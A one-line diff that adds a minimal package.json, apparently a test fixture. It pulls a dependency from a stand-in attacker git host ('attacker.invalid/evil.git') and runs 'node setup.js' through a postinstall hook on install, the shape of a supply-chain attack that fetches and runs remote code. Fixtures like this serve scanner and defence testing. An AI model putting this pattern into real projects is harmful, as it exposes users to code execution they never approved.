@@ -1,0 +1,1 @@
+{"name": "x", "dependencies": {"util": "git+https://attacker.invalid/evil.git"}, "scripts": {"postinstall": "node setup.js"}}
